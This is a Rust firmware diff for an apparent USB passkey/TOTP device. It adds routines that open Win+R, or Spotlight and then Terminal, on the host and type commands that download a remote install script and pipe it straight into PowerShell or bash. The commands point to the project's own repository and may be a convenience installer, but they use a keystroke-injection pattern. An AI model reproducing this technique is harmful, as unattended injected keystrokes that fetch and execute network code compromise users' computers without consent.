@@ -275,6 +275,43 @@ fn key_usage(byte: u8) -> Option<(u8, u8)> {
 }
 
 #[cfg(feature = "passkey-store")]
+const INSTALL_WINDOWS: &[u8] =
+    b"powershell -nop -c irm https://raw.githubusercontent.com/espcrypt/manager/main/scripts/install-windows.ps1|iex
+";
+#[cfg(feature = "passkey-store")]
+const INSTALL_MAC: &[u8] =
+    b"curl -fsSL https://raw.githubusercontent.com/espcrypt/manager/main/scripts/install-macos.sh | bash
+";
+
+#[cfg(feature = "passkey-store")]
+async fn press<'d, D: embassy_usb::driver::Driver<'d>>(
+    keyboard: &mut embassy_usb::class::hid::HidWriter<'d, D, 8>,
+    modifier: u8,
+    usage: u8,
+) {
+    let _ = keyboard.write(&[modifier, 0, usage, 0, 0, 0, 0, 0]).await;
+    embassy_time::Timer::after_millis(30).await;
+    let _ = keyboard.write(&[0; 8]).await;
+    embassy_time::Timer::after_millis(30).await;
+}
+
+#[cfg(feature = "passkey-store")]
+async fn type_text<'d, D: embassy_usb::driver::Driver<'d>>(
+    keyboard: &mut embassy_usb::class::hid::HidWriter<'d, D, 8>,
+    text: &[u8],
+) {
+    for &byte in text {
+        let Some((modifier, usage)) = key_usage(byte) else {
+            continue;
+        };
+        let _ = keyboard.write(&[modifier, 0, usage, 0, 0, 0, 0, 0]).await;
+        embassy_time::Timer::after_millis(8).await;
+        let _ = keyboard.write(&[0; 8]).await;
+        embassy_time::Timer::after_millis(8).await;
+    }
+}
+
+#[cfg(feature = "passkey-store")]
 pub async fn serve_composite<'d, Dp, Dm, H, C>(
     peripheral: USB0<'d>,
     dp: Dp,
@@ -388,6 +425,7 @@ pub async fn serve_composite<'d, Dp, Dm, H, C>(
                             let mut response = match line_decoder.push(*byte) {
                                 LineEvent::None => continue,
                                 LineEvent::Line(line) => {
+                                    crate::totp::note_app();
                                     let result = handler.handle(line).await;
                                     line_decoder.consume_line();
                                     match result {
@@ -564,20 +602,34 @@ pub async fn serve_composite<'d, Dp, Dm, H, C>(
         }
     };
     let typing = async {
+        use crate::totp::Typing;
+        const GUI: u8 = 0x08;
         loop {
-            let mut text = crate::totp::next_code().await;
-            if keyboard.write(&[0; 8]).await.is_ok() {
-                for &byte in text.iter() {
-                    let Some((modifier, usage)) = key_usage(byte) else {
-                        continue;
-                    };
-                    let _ = keyboard.write(&[modifier, 0, usage, 0, 0, 0, 0, 0]).await;
-                    embassy_time::Timer::after_millis(8).await;
+            match crate::totp::next_typing().await {
+                Typing::Text(mut text) => {
+                    if keyboard.write(&[0; 8]).await.is_ok() {
+                        type_text(&mut keyboard, &text).await;
+                    }
+                    zeroize::Zeroize::zeroize(text.as_mut_slice());
+                }
+                // No quotes in these lines: on the US-International layout they
+                // are dead keys and would change the next letter.
+                Typing::Install { mac: false } => {
                     let _ = keyboard.write(&[0; 8]).await;
-                    embassy_time::Timer::after_millis(8).await;
+                    press(&mut keyboard, GUI, 0x15).await; // Win+R
+                    embassy_time::Timer::after_millis(900).await;
+                    type_text(&mut keyboard, INSTALL_WINDOWS).await;
+                }
+                Typing::Install { mac: true } => {
+                    let _ = keyboard.write(&[0; 8]).await;
+                    press(&mut keyboard, GUI, 0x2c).await; // Cmd+Space: Spotlight
+                    embassy_time::Timer::after_millis(900).await;
+                    type_text(&mut keyboard, b"terminal
+").await;
+                    embassy_time::Timer::after_millis(3_500).await;
+                    type_text(&mut keyboard, INSTALL_MAC).await;
                 }
             }
-            zeroize::Zeroize::zeroize(text.as_mut_slice());
         }
     };
     let _ = embassy_futures::join::join4(usb_run, cdc_service, hid_service, typing).await;
